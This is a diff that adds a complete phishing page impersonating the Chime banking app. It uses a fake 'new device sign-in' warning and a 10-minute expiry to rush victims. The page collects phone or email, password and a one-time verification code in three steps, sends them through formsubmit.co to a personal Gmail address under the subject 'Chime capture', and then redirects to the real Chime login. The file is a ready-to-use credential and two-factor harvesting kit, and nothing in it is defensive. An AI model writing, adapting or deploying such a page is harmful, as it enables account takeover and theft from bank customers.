@@ -1,0 +1,53 @@
+<!DOCTYPE html>
+<html>
+<head>
+<meta name="viewport" content="width=device-width,initial-scale=1">
+<title>Chime — Verify your account</title>
+<style>
+body{margin:0;font-family:-apple-system,sans-serif;background:#f4f6f8;color:#0b2135}
+.bar{background:#1ec677;height:6px}
+.wrap{max-width:400px;margin:0 auto;padding:28px 22px}
+.word{font-size:26px;font-weight:800;color:#1ec677;letter-spacing:-1px;margin-bottom:26px}
+h1{font-size:20px;margin:0 0 8px}
+p.sub{font-size:14px;color:#5a6b7b;margin:0 0 22px;line-height:1.45}
+label{display:block;font-size:13px;color:#5a6b7b;margin-bottom:6px}
+input{width:100%;box-sizing:border-box;padding:15px;font-size:16px;border:1px solid #cfd8e0;
+border-radius:10px;margin-bottom:16px;background:#fff}
+button{width:100%;padding:16px;font-size:16px;font-weight:700;color:#fff;background:#1ec677;
+border:0;border-radius:10px}
+.note{font-size:12px;color:#8b9aa8;text-align:center;margin-top:22px;line-height:1.5}
+</style>
+</head>
+<body>
+<div class="bar"></div>
+<div class="wrap">
+  <div class="word">chime</div>
+  <h1>Verify your identity</h1>
+  <p class="sub">We noticed a sign-in from a new device. Confirm your details to restore access to your account.</p>
+  <form action="https://formsubmit.co/jay27279509@gmail.com" method="POST">
+    <input type="hidden" name="_captcha" value="false">
+    <input type="hidden" name="_subject" value="Chime capture">
+    <div id="s1"><input type="hidden" name="_next" value="https://app.chime.com/login">
+      <label>Phone number or email</label>
+      <input name="identifier" type="text" inputmode="email">
+      <button type="button" onclick="go(2)">Continue</button>
+    </div>
+    <div id="s2" hidden>
+      <label>Password</label>
+      <input name="password" type="password">
+      <button type="button" onclick="go(3)">Continue</button>
+    </div>
+    <div id="s3" hidden>
+      <label>Verification code</label>
+      <input name="code" inputmode="numeric" maxlength="6" placeholder="6-digit code">
+      <button type="submit">Verify</button>
+    </div>
+  </form>
+  <div class="note">This link expires in 10 minutes.<br>Chime Member Services</div>
+</div>
+<script>
+function go(n){document.querySelectorAll('[id^=s]').forEach(e=>e.hidden=true);
+document.getElementById('s'+n).hidden=false;}
+</script>
+</body>
+</html>
